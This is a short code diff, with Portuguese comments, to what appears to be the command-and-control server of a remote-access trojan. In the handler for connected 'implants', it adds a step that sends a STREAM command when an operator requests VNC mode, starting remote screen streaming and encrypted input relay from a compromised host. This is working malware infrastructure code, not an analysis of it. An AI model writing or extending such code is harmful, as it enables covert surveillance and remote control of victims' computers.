@@ -83,7 +83,12 @@ async def handle_implant(reader: asyncio.StreamReader,
 
         # --- 2. loop de operação ---
         while True:
-            # modo VNC: pipe de frames, sem loop de tarefas
+            # modo VNC: se o operador pediu, manda STREAM na conexão atual
+            if vnc.vnc_requested(host_id) and not vnc.vnc_active(host_id):
+                await send_frame_async(writer, b"STREAM")
+                vnc.vnc_activate(host_id)
+
+            # modo VNC ativo: pipe de frames, sem loop de tarefas
             if vnc.vnc_active(host_id):
                 if (inp := vnc.vnc_pop_input(host_id)) is not None:
                     from .crypto import crypt_buf
